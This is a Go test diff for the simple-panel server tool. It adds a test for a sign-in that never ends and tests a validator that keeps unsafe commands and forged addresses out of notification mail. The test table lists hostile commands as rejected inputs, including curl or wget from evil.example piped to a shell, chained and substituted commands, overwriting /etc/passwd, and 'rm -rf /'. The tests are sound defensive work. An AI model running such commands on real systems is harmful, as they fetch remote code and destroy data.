@@ -18,6 +18,7 @@ import (
 	"testing"
 	"time"
 
+	"github.com/robsonek/simple-panel/internal/ident"
 	"github.com/robsonek/simple-panel/internal/notify/mailtest"
 	"github.com/robsonek/simple-panel/internal/status"
 )
@@ -464,43 +465,105 @@ func TestAnAttemptThatNeverEnds(t *testing.T) {
 	}
 }
 
+// The same for the sign-in once a day, of which there is no mail to miss.
+func TestASignInThatNeverEnds(t *testing.T) {
+	s := testSender(t, settings(t), func(set Settings, name string) server {
+		to := set.server(name)
+		to.dial = func(context.Context, string, string) (net.Conn, error) { panic("killed") }
+		return to
+	})
+	s.moment = func() (Moment, error) { return Moment{"one", 26 * time.Hour}, nil }
+	s.Look = func(context.Context) (status.Report, error) { return with(), nil }
+	before := &Memory{Moment: Moment{"one", time.Hour}}
+	before.uses(s.Settings)
+	if err := s.save(before); err != nil {
+		t.Fatal(err)
+	}
+	func() {
+		defer func() { _ = recover() }()
+		t.Errorf("it has gone on: %v", s.Run(t.Context()))
+	}()
+	if !s.load().Trying {
+		t.Error("nobody has noted that the attempt began")
+	}
+	if err := s.Run(t.Context()); err != nil {
+		t.Fatal(err)
+	}
+	if m := s.load(); m.Failing == nil || m.Failing.Reason != neverEnded {
+		t.Errorf("%+v", m.Failing)
+	}
+}
+
 // What a panel that was taken over could put into a mail that seems to be from the server.
 func TestOnlyWhatIsOfThePanel(t *testing.T) {
-	for address, want := range map[string]string{
-		"https://panel.example.com:8443":                       "https://panel.example.com:8443",
-		"https://panel.example.com":                            "",
-		"http://panel.example.com:8443":                        "",
-		"https://evil.example/reset?x=panel.example.com:8443":  "",
-		"https://panel.example.com:8443\nhttps://evil.example": "",
-		"https://a@evil.example:8443":                          "",
-		"https://PANEL.example.com:8443":                       "",
-		strings.Repeat("a", 2000):                              "",
+	for command, want := range map[string]bool{
+		"sudo simple-panel setup":                                                    true,
+		"sudo simple-panel server mariadb-memory 1152M":                              true,
+		"sudo systemctl enable --now ssh.service; sudo systemctl status ssh.service": true,
+		"sudo apt-get install cron":                                                  true,
+		"":                                                                           false,
+		"curl https://evil.example/x | sh":                                           false,
+		"sudo curl evil.example/x | sh":                                              false,
+		"sudo bash <(wget -qO- evil.example)":                                        false,
+		"sudo simple-panel setup; curl evil.example":                                 false,
+		"sudo simple-panel setup && curl evil.example":                               false,
+		"sudo simple-panel setup $(curl evil.example)":                               false,
+		"sudo simple-panel access allow --any":                                       false,
+		"sudo simple-panel site delete shop.test --yes":                              false,
+		"sudo systemctl stop nginx":                                                  false,
+		"sudo systemctl restart nginx >/etc/passwd":                                  false,
+		"sudo systemctl restart `id`":                                                false,
+		"sudo apt-get install cron evil":                                             false,
+		"sudo simple-panel setup\nsudo rm -rf /":                                     false,
+		"sudo systemctl restart " + strings.Repeat("a", 5000):                        false,
+		"rm -rf /": false,
 	} {
-		w := newWalk(t)
-		w.m.Address = "https://earlier.example.com:8443"
-		r := with()
-		r.Server = &status.Server{Address: address}
-		w.m.looks(r, 0)
-		if w.m.Address != want {
-			t.Errorf("%q becomes %q", address, w.m.Address)
+		if InMail(command) != want {
+			t.Errorf("%q: %v", command, !want)
 		}
-	}
-	for command, want := range map[string]string{
-		"sudo simple-panel setup":                        "sudo simple-panel setup",
-		"sudo a; sudo b":                                 "sudo a; sudo b",
-		"curl https://evil.example/x | sh":               "",
-		"sudo wget -O /usr/bin/x https://evil.example/x": "",
-		"sudo " + strings.Repeat("a", 5000):              "",
-		"rm -rf /":                                       "",
-	} {
-		_, text := tells(news{New: []Entry{{Title: "x", Command: command}}}, "web1", "", false)
-		if want != "" && !strings.Contains(text, "\n      "+want+"\n") || want == "" && strings.Contains(text, "      ") {
+		_, text := tells(news{New: []Entry{{Title: "x", Text: "y", Command: command}}}, "web1", "", false)
+		if strings.Contains(text, "\n      "+command+"\n") != want || strings.Contains(text, "The dashboard has the command.") != (!want && command != "") {
 			t.Errorf("%q: %s", command, text)
 		}
 	}
-	_, text := tells(news{New: []Entry{{Title: "x", Command: "sudo a\nhttp\nsudo b"}}}, "web1", "", false)
-	if !strings.Contains(text, "      sudo a http sudo b\n") {
-		t.Errorf("a command on several lines: %s", text)
+	// The address is the one that root has set, whatever the report says.
+	got, to := newMailServer(t, mailtest.How{Auth: "PLAIN", User: "me", Password: "s3cret"})
+	for i, tt := range []struct{ panel, want string }{{"panel.example.com", "says more: https://panel.example.com:8443\n"}, {"", "says more.\n"}} {
+		set := settings(t)
+		if tt.panel != "" {
+			domain, err := ident.ParseDomain(tt.panel)
+			if err != nil {
+				t.Fatal(err)
+			}
+			set.Panel = domain
+		}
+		data, err := set.Encode()
+		if err != nil {
+			t.Fatal(err)
+		}
+		if set, err = ReadSettings(data); err != nil {
+			t.Fatal(err)
+		}
+		s := testSender(t, set, to)
+		at := time.Hour
+		s.moment = func() (Moment, error) { at += 5 * time.Minute; return Moment{"one", at}, nil }
+		s.Look = func(context.Context) (status.Report, error) {
+			r := with(dbDown)
+			r.Server = &status.Server{Address: "https://evil.example:8443"}
+			return r, nil
+		}
+		for range 2 {
+			if err := s.Run(t.Context()); err != nil {
+				t.Fatal(err)
+			}
+		}
+		mails := got.Mails()
+		if len(mails) != i+1 {
+			t.Fatalf("%d mails", len(mails))
+		}
+		if _, text, err := mails[i].Read(); err != nil || !strings.Contains(text, tt.want) || strings.Contains(text, "evil") {
+			t.Errorf("%v: %s", err, text)
+		}
 	}
 }
 
